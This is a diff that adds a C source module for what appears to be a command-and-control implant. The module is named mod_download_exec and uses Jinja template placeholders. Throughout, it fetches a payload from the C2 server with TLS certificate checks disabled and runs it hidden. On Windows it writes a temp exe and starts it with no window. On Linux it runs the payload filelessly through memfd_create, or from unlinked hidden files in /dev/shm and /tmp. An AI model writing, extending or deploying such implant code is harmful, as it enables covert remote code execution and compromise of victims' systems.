@@ -1,0 +1,434 @@
+#include "mod_download_exec.h"
+#include "c2_cmd.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <windows.h>
+#include <winhttp.h>
+#include "winhttp_dynamic.h"
+#else
+#include <unistd.h>
+#include <fcntl.h>
+#include <sys/stat.h>
+#include <sys/syscall.h>
+#include <sys/wait.h>
+#include <sys/socket.h>
+#include <sys/time.h>
+#include <netdb.h>
+#endif
+
+static int de_done = 0;
+
+int mod_download_exec_init(void) {
+    de_done = 0;
+    return 0;
+}
+
+void mod_download_exec_cleanup(void) {}
+
+#ifdef _WIN32
+
+static unsigned char *download_to_mem(const char *url, int *out_size) {
+    *out_size = 0;
+
+    wchar_t wurl[1024];
+    MultiByteToWideChar(CP_ACP, 0, url, -1, wurl, 1024);
+
+    URL_COMPONENTSW uc;
+    wchar_t host[256], path[512];
+    ZeroMemory(&uc, sizeof(uc));
+    uc.dwStructSize     = sizeof(uc);
+    uc.lpszHostName     = host;
+    uc.dwHostNameLength = 256;
+    uc.lpszUrlPath      = path;
+    uc.dwUrlPathLength  = 512;
+    if (!WinHttpCrackUrl(wurl, 0, 0, &uc)) return NULL;
+
+    int use_ssl = (uc.nScheme == INTERNET_SCHEME_HTTPS);
+
+    HINTERNET hSession = WinHttpOpen(L"Mozilla/5.0",
+        WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, NULL, NULL, 0);
+    if (!hSession) return NULL;
+
+    HINTERNET hConnect = WinHttpConnect(hSession, host, uc.nPort, 0);
+    if (!hConnect) { WinHttpCloseHandle(hSession); return NULL; }
+
+    HINTERNET hReq = WinHttpOpenRequest(hConnect, L"GET", path,
+        NULL, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES,
+        use_ssl ? WINHTTP_FLAG_SECURE : 0);
+    if (!hReq) {
+        WinHttpCloseHandle(hConnect);
+        WinHttpCloseHandle(hSession);
+        return NULL;
+    }
+
+    if (use_ssl) {
+        DWORD flags = SECURITY_FLAG_IGNORE_UNKNOWN_CA |
+                      SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
+                      SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
+                      SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
+        WinHttpSetOption(hReq, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+    }
+
+    if (!WinHttpSendRequest(hReq, NULL, 0, NULL, 0, 0, 0) ||
+        !WinHttpReceiveResponse(hReq, NULL)) {
+        WinHttpCloseHandle(hReq);
+        WinHttpCloseHandle(hConnect);
+        WinHttpCloseHandle(hSession);
+        return NULL;
+    }
+
+    int capacity = 1024 * 1024;
+    unsigned char *buf = (unsigned char *)malloc(capacity);
+    if (!buf) {
+        WinHttpCloseHandle(hReq);
+        WinHttpCloseHandle(hConnect);
+        WinHttpCloseHandle(hSession);
+        return NULL;
+    }
+    int total = 0;
+    DWORD n;
+
+    while (WinHttpReadData(hReq, buf + total, capacity - total, &n) && n > 0) {
+        total += (int)n;
+        if (total + 4096 >= capacity) {
+            capacity *= 2;
+            unsigned char *nb = (unsigned char *)realloc(buf, capacity);
+            if (!nb) { free(buf); buf = NULL; total = 0; break; }
+            buf = nb;
+        }
+    }
+
+    WinHttpCloseHandle(hReq);
+    WinHttpCloseHandle(hConnect);
+    WinHttpCloseHandle(hSession);
+
+    if (!buf || total == 0) { free(buf); return NULL; }
+    *out_size = total;
+    return buf;
+}
+
+static int exec_pe_spawn(unsigned char *pe, int pe_size) {
+    char tmp_dir[MAX_PATH];
+    char tmp_path[MAX_PATH];
+
+    if (!GetTempPathA(MAX_PATH, tmp_dir)) return -1;
+
+    LARGE_INTEGER pc;
+    QueryPerformanceCounter(&pc);
+    snprintf(tmp_path, MAX_PATH, "%s%08x.exe",
+             tmp_dir, (unsigned)(pc.LowPart ^ GetTickCount()));
+
+    HANDLE hFile = CreateFileA(tmp_path, GENERIC_WRITE, 0, NULL,
+                               CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) return -1;
+
+    DWORD written;
+    WriteFile(hFile, pe, pe_size, &written, NULL);
+    CloseHandle(hFile);
+
+    if ((int)written != pe_size) {
+        DeleteFileA(tmp_path);
+        return -1;
+    }
+
+    STARTUPINFOA si;
+    PROCESS_INFORMATION pi;
+    ZeroMemory(&si, sizeof(si));
+    si.cb = sizeof(si);
+    ZeroMemory(&pi, sizeof(pi));
+
+    if (!CreateProcessA(tmp_path, NULL, NULL, NULL, FALSE,
+                        CREATE_NO_WINDOW | CREATE_NEW_PROCESS_GROUP,
+                        NULL, tmp_dir, &si, &pi)) {
+        DeleteFileA(tmp_path);
+        return -1;
+    }
+
+    CloseHandle(pi.hProcess);
+    CloseHandle(pi.hThread);
+    return 0;
+}
+
+#else
+
+/* Native HTTP GET for plain http:// URLs — no external deps */
+static unsigned char *_de_native_get(const char *url, int *out_size) {
+    *out_size = 0;
+    if (strncmp(url, "http://", 7) != 0) return NULL;
+    const char *p = url + 7;
+    char host[256]; int port = 80;
+    const char *sl = strchr(p, '/');
+    const char *co = strchr(p, ':');
+    int hlen;
+    if (co && (!sl || co < sl)) { hlen=(int)(co-p); port=atoi(co+1); }
+    else if (sl) { hlen=(int)(sl-p); }
+    else { hlen=(int)strlen(p); }
+    if (hlen>=256) return NULL;
+    memcpy(host, p, hlen); host[hlen]='\0';
+    const char *path = sl ? sl : "/";
+
+    struct addrinfo hints={0},*res=NULL;
+    hints.ai_family=AF_UNSPEC; hints.ai_socktype=SOCK_STREAM;
+    char ps[8]; snprintf(ps,sizeof(ps),"%d",port);
+    if (getaddrinfo(host,ps,&hints,&res)!=0||!res) return NULL;
+    int s=socket(res->ai_family,SOCK_STREAM,res->ai_protocol);
+    if (s>=0){
+        struct timeval tv={30,0};
+        setsockopt(s,SOL_SOCKET,SO_RCVTIMEO,&tv,sizeof(tv));
+        setsockopt(s,SOL_SOCKET,SO_SNDTIMEO,&tv,sizeof(tv));
+        if(connect(s,res->ai_addr,res->ai_addrlen)!=0){close(s);s=-1;}
+    }
+    freeaddrinfo(res);
+    if (s<0) return NULL;
+
+    char hdr[1024]; int hlen2;
+    hlen2=snprintf(hdr,sizeof(hdr),"GET %s HTTP/1.1\r\nHost: %s\r\nConnection: close\r\nUser-Agent: Mozilla/5.0\r\n\r\n",path,host);
+    send(s,hdr,hlen2,0);
+
+    int cap=1024*1024, rlen=0;
+    unsigned char *rbuf=(unsigned char*)malloc(cap);
+    if(!rbuf){close(s);return NULL;}
+    while(1){
+        if(rlen+4096>=cap){
+            unsigned char *nb=(unsigned char*)realloc(rbuf,cap*2);
+            if(!nb)break; rbuf=nb; cap*=2;
+        }
+        int n=(int)recv(s,(char*)rbuf+rlen,cap-rlen-1,0); if(n<=0)break; rlen+=n;
+    }
+    close(s);
+    if(!rlen){free(rbuf);return NULL;}
+    rbuf[rlen]='\0';
+    char *split=strstr((char*)rbuf,"\r\n\r\n");
+    if(!split){free(rbuf);return NULL;}
+    int body_off=(int)(split+4-(char*)rbuf);
+    int body_len=rlen-body_off;
+    if(body_len<=0){free(rbuf);return NULL;}
+    unsigned char *result=(unsigned char*)malloc(body_len);
+    if(!result){free(rbuf);return NULL;}
+    memcpy(result,rbuf+body_off,body_len);
+    free(rbuf); *out_size=body_len;
+    return result;
+}
+
+static unsigned char *download_to_mem(const char *url, int *out_size) {
+    *out_size = 0;
+
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd), "curl -sk '%s' 2>/dev/null", url);
+    FILE *p = popen(cmd, "r");
+    if (!p) {
+        snprintf(cmd, sizeof(cmd), "wget -q --no-check-certificate -O - '%s' 2>/dev/null", url);
+        p = popen(cmd, "r");
+    }
+    if (p) {
+        int capacity = 1024 * 1024;
+        unsigned char *buf = (unsigned char *)malloc(capacity);
+        if (!buf) { pclose(p); goto native_fallback; }
+        int total = 0;
+        while (1) {
+            int n = (int)fread(buf + total, 1, capacity - total, p);
+            if (n <= 0) break;
+            total += n;
+            if (total + 4096 >= capacity) {
+                capacity *= 2;
+                unsigned char *nb = (unsigned char *)realloc(buf, capacity);
+                if (!nb) { free(buf); pclose(p); goto native_fallback; }
+                buf = nb;
+            }
+        }
+        pclose(p);
+        if (total == 0) { free(buf); goto native_fallback; }
+        *out_size = total;
+        return buf;
+    }
+
+native_fallback:
+    return _de_native_get(url, out_size);
+}
+
+/* returns 1=ELF, 2=script */
+static int detect_payload_type(const unsigned char *data, int size) {
+    if (size >= 4 &&
+        data[0] == 0x7f && data[1] == 'E' &&
+        data[2] == 'L'  && data[3] == 'F') return 1;
+    if (size >= 2 && data[0] == '#' && data[1] == '!') return 2;
+    /* heuristic: >85% printable ASCII bytes → script */
+    int check = size < 512 ? size : 512, pr = 0;
+    for (int i = 0; i < check; i++)
+        if (data[i] >= 0x09 && data[i] <= 0x7e) pr++;
+    return (check > 0 && pr * 100 / check > 85) ? 2 : 1;
+}
+
+/* ELF: memfd_create (fileless) then disk fallback (/dev/shm or /tmp) */
+static int exec_elf(const unsigned char *data, int size) {
+    extern char **environ;
+
+    /* attempt 1: memfd_create — fully fileless */
+    int mfd = (int)syscall(SYS_memfd_create, "", 1);
+    if (mfd >= 0) {
+        int w = 0;
+        while (w < size) {
+            int n = (int)write(mfd, data + w, size - w);
+            if (n <= 0) { close(mfd); mfd = -1; break; }
+            w += n;
+        }
+    }
+    if (mfd >= 0) {
+        pid_t pid = fork();
+        if (pid == 0) {
+            setsid();
+            char fdpath[64];
+            snprintf(fdpath, sizeof(fdpath), "/proc/self/fd/%d", mfd);
+            char *argv[] = { fdpath, NULL };
+            fexecve(mfd, argv, environ);
+            execv(fdpath, argv);
+            _exit(127);
+        }
+        close(mfd);
+        if (pid > 0) return 0;
+    }
+
+    /* attempt 2: write to /dev/shm or /tmp; child opens fd + unlinks before exec */
+    static const char *dirs[] = { "/dev/shm", "/tmp", NULL };
+    for (int i = 0; dirs[i]; i++) {
+        char tmp[128];
+        snprintf(tmp, sizeof(tmp), "%s/.%u", dirs[i], (unsigned)getpid());
+        FILE *f = fopen(tmp, "wb");
+        if (!f) continue;
+        fwrite(data, 1, size, f);
+        fclose(f);
+        chmod(tmp, 0700);
+        pid_t pid = fork();
+        if (pid == 0) {
+            setsid();
+            /* open fd then unlink: dir entry gone but fd keeps inode alive */
+            int exe_fd = open(tmp, O_RDONLY);
+            unlink(tmp);
+            if (exe_fd >= 0) {
+                char fdpath[64];
+                snprintf(fdpath, sizeof(fdpath), "/proc/self/fd/%d", exe_fd);
+                char *argv[] = { fdpath, NULL };
+                execv(fdpath, argv);
+            }
+            _exit(127);
+        }
+        unlink(tmp); /* parent cleans up if child failed before unlink */
+        if (pid > 0) return 0;
+    }
+    return -1;
+}
+
+/* script: detect shebang interpreter, pipe data to its stdin */
+static int exec_script(const unsigned char *data, int size) {
+    extern char **environ;
+
+    /* extract interpreter from shebang, default /bin/sh */
+    char interp[128] = "/bin/sh";
+    if (size > 2 && data[0] == '#' && data[1] == '!') {
+        int end = 2;
+        while (end < size && data[end] != '\n' && (end - 2) < (int)sizeof(interp) - 1)
+            end++;
+        int ilen = end - 2;
+        if (ilen > 0 && ilen < (int)sizeof(interp)) {
+            memcpy(interp, data + 2, ilen);
+            interp[ilen] = '\0';
+            /* take only the path — strip args after first space/tab */
+            for (int j = 0; interp[j]; j++)
+                if (interp[j] == ' ' || interp[j] == '\t') { interp[j] = '\0'; break; }
+        }
+    }
+
+    /* fork + pipe script to interpreter stdin */
+    int pfd[2];
+    if (pipe(pfd) == 0) {
+        pid_t pid = fork();
+        if (pid == 0) {
+            close(pfd[1]);
+            dup2(pfd[0], STDIN_FILENO);
+            close(pfd[0]);
+            setsid();
+            char *argv[] = { interp, NULL };
+            execve(interp, argv, environ);
+            _exit(127);
+        }
+        close(pfd[0]);
+        if (pid > 0) {
+            int w = 0;
+            while (w < size) {
+                int n = (int)write(pfd[1], data + w, size - w);
+                if (n <= 0) break;
+                w += n;
+            }
+            close(pfd[1]);
+            return 0;
+        }
+        close(pfd[1]);
+    }
+
+    /* pipe failed — write to temp file and exec interpreter on it */
+    char tmp[128];
+    snprintf(tmp, sizeof(tmp), "/tmp/.s%u.sh", (unsigned)getpid());
+    FILE *f = fopen(tmp, "w");
+    if (!f) return -1;
+    fwrite(data, 1, size, f);
+    fclose(f);
+    chmod(tmp, 0700);
+    pid_t pid = fork();
+    if (pid == 0) {
+        setsid();
+        char *argv[] = { interp, tmp, NULL };
+        execve(interp, argv, environ);
+        _exit(127);
+    }
+    unlink(tmp);
+    return pid > 0 ? 0 : -1;
+}
+
+#endif
+
+static int do_download_exec(const char *host, int port, const char *filename) {
+    char url[512];
+{% if mod.url is defined %}
+    if (!filename || !filename[0]) {
+        snprintf(url, sizeof(url), "%s", "{{ mod.url }}");
+    } else {
+        snprintf(url, sizeof(url), "http%s://%s:%d/payload/%s",
+                 (port == 443 || port == 8443) ? "s" : "", host, port, filename);
+    }
+{% else %}
+    const char *fname = (filename && filename[0]) ? filename : "{{ mod.filename | default('payload.exe') }}";
+    snprintf(url, sizeof(url), "http%s://%s:%d/payload/%s",
+             (port == 443 || port == 8443) ? "s" : "", host, port, fname);
+{% endif %}
+
+    int dl_size = 0;
+    unsigned char *payload = download_to_mem(url, &dl_size);
+    if (!payload || dl_size == 0) return -1;
+
+#ifdef _WIN32
+    exec_pe_spawn(payload, dl_size);
+#else
+    if (detect_payload_type(payload, dl_size) == 2)
+        exec_script(payload, dl_size);
+    else
+        exec_elf(payload, dl_size);
+#endif
+
+    free(payload);
+    return 0;
+}
+
+int mod_download_exec_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
+
+int mod_download_exec_trigger(const char *host, int port) {
+    const char *arg = c2_cmd_get_arg();
+    return do_download_exec(host, port, arg);
+}
